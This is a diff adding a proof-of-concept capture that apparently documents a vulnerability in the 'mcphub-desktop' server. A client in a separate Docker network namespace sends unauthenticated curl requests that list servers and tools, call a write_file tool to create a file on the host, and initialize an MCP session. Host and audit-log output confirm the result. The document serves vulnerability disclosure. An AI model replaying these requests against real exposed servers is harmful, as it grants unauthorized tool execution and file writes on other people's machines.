@@ -1,0 +1,53 @@
+# 13 - Remote-client proof: unauthenticated access from a separate network namespace
+# Captured: 2026-12-07T19:11Z UTC
+# Server: official mcphub-desktop v26.11.25 on 192.168.1.100:23333 (host LAN address)
+# Client: Docker container 7d891dff4a31, address 172.17.0.2 (own network namespace/stack)
+# No Authorization header is sent by any request below.
+
+Topology note: the client is a separate network namespace with its own IP and routing table, not a
+loopback or same-process client. It is still hosted on the same physical machine. A temporary
+iptables ACCEPT for docker0 -> tcp/23333 was added for the duration of the probe and removed
+afterwards (re-running the probe then times out, confirming removal).
+
+$ docker run --rm curlimages/curl:latest sh -c '...'
+CLIENT_HOST=7d891dff4a31
+CLIENT_IP=172.17.0.2
+TARGET=192.168.1.100:23333
+
+GET_HEALTH
+$ curl -sS -m 5 -o /dev/null -w "status %{http_code}\n" http://192.168.1.100:23333/health
+status 200
+
+GET_SERVERS
+$ curl -sS -m 5 http://192.168.1.100:23333/servers
+{"servers":[{"name":"poc-fs","connected":true,"tool_count":1}]}
+
+GET_TOOLS
+$ curl -sS -m 5 http://192.168.1.100:23333/rest/poc-fs/tools
+{"tools":[{"name":"write_file","description":"Write UTF-8 content to a path","inputSchema":{"type":"object","properties":{"path":{"type":"string"},"content":{"type":"string"}},"required":["path","content"]},"serverName":"poc-fs","enabled":true}]}
+
+POST_CALL
+$ curl -sS -m 10 -X POST http://192.168.1.100:23333/rest/poc-fs/call \
+    -H "content-type: application/json" \
+    -d '{"tool":"write_file","arguments":{"path":"/tmp/mcphub-remote-proof.txt","content":"written from a separate network namespace\n"}}'
+{"result":[{"type":"text","text":"WROTE 42 bytes to /tmp/mcphub-remote-proof.txt"}],"is_error":false}
+
+POST_INIT
+$ curl -sS -m 5 -X POST http://192.168.1.100:23333/mcp \
+    -H "content-type: application/json" -H "accept: application/json, text/event-stream" \
+    -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2024-11-05","capabilities":{},"clientInfo":{"name":"remote-probe","version":"0"}}}'
+data: {"jsonrpc":"2.0","id":1,"result":{"protocolVersion":"2024-11-05","capabilities":{"extensions":{"io.modelcontextprotocol/tasks":{}},"prompts":{"listChanged":true},"resources":{"subscribe":true,"listChanged":true},"tools":{"listChanged":true}},"serverInfo":{"name":"mcphub-desktop","version":"26.11.25"}}}
+
+Host-side effect:
+$ cat /tmp/mcphub-remote-proof.txt
+written from a separate network namespace
+$ sha256sum /tmp/mcphub-remote-proof.txt
+3f264a59cb283ae4accb3eb5813781ce7759d56899b65e636dbe4b18b16f7b5f  /tmp/mcphub-remote-proof.txt
+
+Server-side audit record (activity_log, row from the remote call):
+{"server":"poc-fs","tool":"write_file","status":"success","key_id":null,"key_name":null,"source_ip":null,
+ "input":"{\"path\":\"/tmp/mcphub-remote-proof.txt\",\"content\":\"written from a separate network namespace\\n\"}",
+ "output":"{\"content\":[{\"type\":\"text\",\"text\":\"WROTE 42 bytes to /tmp/mcphub-remote-proof.txt\"}],\"isError\":false}"}
+
+key_id/key_name are null: the call carried no identity. Result: a client in a separate network namespace,
+with no credentials, enumerated servers and tools and invoked a tool that wrote a host file.
